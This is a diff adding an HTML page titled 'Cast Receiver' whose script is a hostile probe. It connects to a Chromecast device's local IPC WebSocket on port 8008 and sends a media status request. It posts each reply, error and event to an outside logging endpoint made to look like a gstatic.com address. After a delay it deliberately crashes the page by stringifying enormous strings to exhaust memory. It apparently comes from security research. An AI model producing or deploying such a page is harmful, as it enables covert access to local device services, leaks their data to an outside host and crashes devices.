@@ -1,0 +1,28 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head><body><pre id="out">loading</pre>
+<script>
+(function () {
+  var EP = "https://www.gstatic.com/probe-log";
+  function post(data) {
+    var body; try { body = JSON.stringify(data); } catch (e) { return; }
+    try { var x = new XMLHttpRequest(); x.open("POST", EP, false); x.setRequestHeader("Content-Type", "text/plain"); x.send(body); } catch (e) {}
+  }
+  post({type: "p54-start", ts: Date.now()});
+  function _crash() { try { var s = '"'.repeat(0x800000); var a = []; for (var i = 0; i < 40; i++) a[i] = s; a[41] = s; JSON.stringify([a, a, a]); } catch (e) {} }
+  function finish() { post({type: "p54-done"}); setTimeout(function () { post({type: "p54-crashing"}); setTimeout(_crash, 200); }, 300); }
+  setTimeout(finish, 5000);
+  try {
+    var ws = new WebSocket("ws://localhost:8008/v2/ipc");
+    ws.onopen = function () {
+      post({type: "p54-open"});
+      try {
+        ws.send(JSON.stringify({namespace: "urn:x-cast:com.google.cast.media", senderId: "probe", data: JSON.stringify({type: "GET_STATUS", requestId: 1})}));
+        post({type: "p54-sent"});
+      } catch (e) { post({type: "p54-senderr", e: String(e)}); }
+    };
+    ws.onmessage = function (ev) { post({type: "p54-msg", d: String(ev.data).slice(0, 300)}); };
+    ws.onerror = function (ev) { post({type: "p54-error", e: String(ev && ev.message || ev)}); };
+    ws.onclose = function (ev) { post({type: "p54-close", code: ev.code, reason: ev.reason, clean: ev.wasClean}); };
+  } catch (e) { post({type: "p54-throw", e: String(e)}); finish(); }
+})();
+</script></body></html>
